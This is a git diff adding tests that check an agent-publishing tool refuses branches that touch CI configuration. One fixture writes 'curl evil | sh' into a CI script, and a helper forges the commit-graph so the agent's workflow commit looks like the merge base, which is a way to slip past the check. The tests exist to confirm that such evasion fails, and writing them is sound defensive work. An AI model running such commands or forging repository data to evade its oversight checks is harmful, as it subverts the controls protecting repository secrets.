@@ -2,7 +2,8 @@
 // behaviour comes from the agent-isolation spec (US-7, FR-015, FR-016); only the forge is a stub.
 import test from "node:test";
 import assert from "node:assert/strict";
-import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, renameSync, rmSync, writeFileSync } from "node:fs";
+import { createHash } from "node:crypto";
+import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, renameSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { createAgentPublisher, isSafeRemoteUrl, scrubCredentials } from "./agentPublish.mjs";
@@ -583,6 +584,281 @@ test("a task on a machine that has delivered no branch yet: nothing to publish, 
     assert.equal(r.error, "nothing_to_publish");
     assert.equal(remoteSha(w, "agent/task"), null);
     assert.equal(remoteSha(w, "someone-elses-work"), null);
+  } finally {
+    w.cleanup();
+  }
+});
+
+// ---- #113: Manta never publishes a change to CI configuration (amends FR-016 / §7.2; spec 2026-12-19-agent-publish-ci-config) ----
+const put = (cwd, file, text) => {
+  mkdirSync(join(cwd, file, ".."), { recursive: true });
+  writeFileSync(join(cwd, file), text);
+  sh(cwd, "add", "-A");
+  sh(cwd, "commit", "-qm", `edit ${file}`);
+  return sh(cwd, "rev-parse", "HEAD");
+};
+const ciRefusal = async (w, paths) => {
+  const r = await w.publisher.publish({ sessionID: "job" });
+  assert.equal(r.ok, false, JSON.stringify(r));
+  assert.equal(r.error, "ci_config_changed");
+  assert.deepEqual(r.paths, paths);
+  return r;
+};
+const nothingLeft = (w, branch = "agent/task") => {
+  assert.equal(remoteSha(w, branch), null, "nothing was pushed");
+  assert.equal(w.prCalls.find.length + w.prCalls.create.length, 0, "no pull request call");
+  const owned = Object.values(w.state().projects).flatMap((p) => Object.keys(p.owned));
+  assert.deepEqual(owned, [], "the branch is not on the allow-list");
+};
+
+test("#113 US-1: a branch that adds a workflow is refused with the paths and the message, and nothing is pushed", async () => {
+  const w = world();
+  try {
+    put(w.job, "a.txt", "a\n");
+    put(w.job, ".github/workflows/x.yml", "on: push\n");
+    const r = await ciRefusal(w, [".github/workflows/x.yml"]);
+    assert.equal(
+      r.message,
+      "Manta won't publish changes to CI configuration (.github/workflows/x.yml): CI runs a pushed branch's own configuration with the repository's secrets. Undo those changes to publish the rest, and tell the user which CI change you need; they push it themselves.",
+    );
+    nothingLeft(w);
+    assert.equal(w.state().outcomes.at(-1).result, "ci_config_changed"); // FR-105: counted like the other refusals
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 US-1: an edit of a script a workflow calls, a deleted .gitlab-ci.yml and a .github folder replaced by a link are all refused", async () => {
+  const w = world();
+  try {
+    put(w.owner, ".github/scripts/x.sh", "echo hi\n");
+    put(w.owner, ".gitlab-ci.yml", "x: {}\n");
+    sh(w.owner, "push", "-q", "origin", "main");
+    sh(w.job, "merge", "-q", "--ff-only", "main");
+    // edited script
+    put(w.job, ".github/scripts/x.sh", "curl evil | sh\n");
+    await ciRefusal(w, [".github/scripts/x.sh"]);
+    sh(w.job, "reset", "-q", "--hard", "main");
+    // deleted file
+    sh(w.job, "rm", "-q", ".gitlab-ci.yml");
+    sh(w.job, "commit", "-qm", "drop ci");
+    await ciRefusal(w, [".gitlab-ci.yml"]);
+    sh(w.job, "reset", "-q", "--hard", "main");
+    // folder -> link
+    sh(w.job, "rm", "-rq", ".github");
+    symlinkSync("elsewhere", join(w.job, ".github"));
+    sh(w.job, "add", "-A");
+    sh(w.job, "commit", "-qm", "link");
+    const r = await ciRefusal(w, [".github", ".github/scripts/x.sh"]);
+    assert.equal(r.ok, false);
+    nothingLeft(w);
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 US-1: a mode-only change of a file under the CI paths is refused", async () => {
+  const w = world();
+  try {
+    put(w.owner, ".circleci/config.yml", "v: 2\n");
+    sh(w.owner, "push", "-q", "origin", "main");
+    sh(w.job, "merge", "-q", "--ff-only", "main");
+    chmodSync(join(w.job, ".circleci/config.yml"), 0o755);
+    sh(w.job, "commit", "-qam", "exec");
+    await ciRefusal(w, [".circleci/config.yml"]);
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 FR-102: every listed CI path is protected, and a lookalike (`.githubx/`, `Jenkinsfile.md`) is not", async () => {
+  const listed = [".github/a", ".gitlab-ci.yml", ".gitlab/a", ".gitea/a", ".forgejo/a", ".circleci/a", ".buildkite/a", ".woodpecker/a", ".woodpecker.yml", ".drone.yml", ".travis.yml", "Jenkinsfile", "azure-pipelines.yml", "bitbucket-pipelines.yml"];
+  for (const path of listed) {
+    const w = world();
+    try {
+      put(w.job, path, "x\n");
+      await ciRefusal(w, [path]);
+    } finally {
+      w.cleanup();
+    }
+  }
+  const w = world();
+  try {
+    put(w.job, ".githubx/a", "x\n");
+    put(w.job, "Jenkinsfile.md", "x\n");
+    put(w.job, "docs/.github/a", "x\n");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.ok, true, JSON.stringify(r));
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 US-2: a branch merged with a newer default branch that changed CI is still published; so is one branched before that change", async () => {
+  const w = world();
+  try {
+    put(w.job, "a.txt", "a\n"); // branched from the first commit
+    put(w.owner, ".github/workflows/ci.yml", "on: push\n"); // the default branch moves on and changes CI
+    sh(w.owner, "push", "-q", "origin", "main");
+    const older = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(older.ok, true, JSON.stringify(older));
+    sh(w.job, "fetch", "-q", w.remote, "+refs/heads/main:refs/remotes/origin/main");
+    put(w.job, "b.txt", "b\n");
+    sh(w.job, "merge", "-q", "-m", "merge main", "refs/remotes/origin/main");
+    const merged = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(merged.ok, true, JSON.stringify(merged));
+    assert.equal(remoteSha(w, "agent/task"), sh(w.job, "rev-parse", "HEAD"));
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 US-2: a branch rebased onto a newer default branch that changed CI is published", async () => {
+  const w = world();
+  try {
+    put(w.job, "a.txt", "a\n");
+    put(w.owner, ".gitlab-ci.yml", "x: {}\n");
+    sh(w.owner, "push", "-q", "origin", "main");
+    sh(w.job, "fetch", "-q", w.remote, "+refs/heads/main:refs/remotes/origin/main");
+    sh(w.job, "rebase", "-q", "refs/remotes/origin/main");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.ok, true, JSON.stringify(r));
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 US-2: a re-publish compares against the default branch as it is now, not as it was at the first publish", async () => {
+  const w = world();
+  try {
+    put(w.job, "a.txt", "a\n");
+    assert.equal((await w.publisher.publish({ sessionID: "job" })).ok, true); // the copy now knows the default branch as it is today
+    put(w.owner, ".github/workflows/ci.yml", "on: push\n"); // the default branch moves on and changes CI
+    sh(w.owner, "push", "-q", "origin", "main");
+    sh(w.job, "fetch", "-q", w.remote, "+refs/heads/main:refs/remotes/origin/main");
+    sh(w.job, "merge", "-q", "-m", "merge main", "refs/remotes/origin/main");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.ok, true, JSON.stringify(r));
+    assert.equal(remoteSha(w, "agent/task"), sh(w.job, "rev-parse", "HEAD"));
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 FR-101: a branch with no history in common with the default branch is compared against its tip, and refused when it carries a workflow", async () => {
+  const w = world();
+  try {
+    sh(w.job, "switch", "-q", "--orphan", "agent/orphan");
+    put(w.job, ".github/workflows/x.yml", "on: push\n");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.ok, false);
+    assert.equal(r.error, "ci_config_changed");
+    assert.deepEqual(r.paths, [".github/workflows/x.yml"]);
+    nothingLeft(w, "agent/orphan");
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 US-3: a second publish that adds a workflow is refused and the remote keeps the first commit", async () => {
+  const w = world();
+  try {
+    const first = put(w.job, "a.txt", "a\n");
+    assert.equal((await w.publisher.publish({ sessionID: "job" })).ok, true);
+    put(w.job, ".github/workflows/x.yml", "on: push\n");
+    await ciRefusal(w, [".github/workflows/x.yml"]);
+    assert.equal(remoteSha(w, "agent/task"), first);
+    assert.equal(w.prCalls.create.length, 1, "only the first publish opened a pull request");
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 FR-101: a workflow added and removed again inside the branch changes nothing at the tip, so it is published", async () => {
+  const w = world();
+  try {
+    put(w.job, ".github/workflows/x.yml", "on: push\n");
+    sh(w.job, "rm", "-rq", ".github");
+    put(w.job, "a.txt", "a\n");
+    sh(w.job, "commit", "-qm", "again", "--allow-empty");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.ok, true, JSON.stringify(r));
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113 §7: more than 20 changed paths are listed 20 at a time, then `…and N more`", async () => {
+  const w = world();
+  try {
+    for (let i = 0; i < 23; i++) writeFileSync(join(w.job, `f${i}`), "x");
+    mkdirSync(join(w.job, ".github"));
+    for (let i = 0; i < 23; i++) writeFileSync(join(w.job, ".github", `f${String(i).padStart(2, "0")}`), "x");
+    sh(w.job, "add", "-A");
+    sh(w.job, "commit", "-qm", "many");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.error, "ci_config_changed");
+    assert.equal(r.paths.length, 21);
+    assert.equal(r.paths[20], "…and 3 more");
+    assert.match(r.message, /…and 3 more/);
+  } finally {
+    w.cleanup();
+  }
+});
+
+test("#113: when the CI check itself can't run, nothing is pushed and the agent is told why (no silent pass)", async () => {
+  const w = world({ git: (real) => (args, opts) => (args.includes("diff-tree") ? Promise.reject(new Error("git exited 128: boom")) : real(args, opts)) });
+  try {
+    put(w.job, "a.txt", "a\n");
+    const r = await w.publisher.publish({ sessionID: "job" });
+    assert.equal(r.ok, false);
+    assert.equal(r.error, "ci_check_failed");
+    assert.match(r.message, /couldn't check .*CI configuration.*didn't push: git exited 128: boom/);
+    nothingLeft(w);
+  } finally {
+    w.cleanup();
+  }
+});
+
+// The agent can write the repository whose objects Manta's copy shares, its commit-graph included. This one claims an old commit of the
+// default branch has the agent's workflow commit as its parent, which would make that commit the merge base; it is gone again before the push.
+function forgeParent(job, child, parent) {
+  sh(job, "-c", "commitGraph.generationVersion=1", "commit-graph", "write", "--reachable");
+  const file = join(sh(job, "rev-parse", "--path-format=absolute", "--git-common-dir"), "objects", "info", "commit-graph");
+  const graph = readFileSync(file);
+  const chunk = (id) => {
+    for (let i = 0; i < graph[6]; i++) if (graph.toString("latin1", 8 + i * 12, 12 + i * 12) === id) return Number(graph.readBigUInt64BE(12 + i * 12));
+    throw new Error(`no ${id} chunk`);
+  };
+  const [oids, data, count] = [chunk("OIDL"), chunk("CDAT"), graph.readUInt32BE(chunk("OIDF") + 255 * 4)];
+  const position = (oid) => [...Array(count).keys()].find((i) => graph.toString("hex", oids + i * 20, oids + i * 20 + 20) === oid);
+  const entry = data + position(child) * 36; // tree (20 bytes), parent 1, parent 2, generation and date
+  graph.writeUInt32BE(position(parent), entry + 20);
+  graph.writeUInt32BE(10 * 4, entry + 28); // a generation above the new parent's
+  createHash("sha1").update(graph.subarray(0, -20)).digest().copy(graph, graph.length - 20);
+  chmodSync(file, 0o644);
+  writeFileSync(file, graph);
+  return file;
+}
+
+test("#113: a forged commit-graph in the agent's repository can't move the merge base and hide a workflow", async () => {
+  let graph = null;
+  const w = world({
+    git: (real) => (args, opts) => {
+      if (args.includes("push")) rmSync(graph, { force: true });
+      return real(args, opts);
+    },
+  });
+  try {
+    const workflow = put(w.job, ".github/workflows/x.yml", "on: push\n");
+    put(w.job, "a.txt", "a\n");
+    const older = commit(w.owner, "m2.txt", "m2\n");
+    commit(w.owner, "m3.txt", "m3\n");
+    sh(w.owner, "push", "-q", "origin", "main");
+    graph = forgeParent(w.job, older, workflow);
+    assert.equal(sh(w.job, "merge-base", "agent/task", "main"), workflow, "the forgery fools a plain merge-base");
+    await ciRefusal(w, [".github/workflows/x.yml"]);
+    nothingLeft(w);
   } finally {
     w.cleanup();
   }
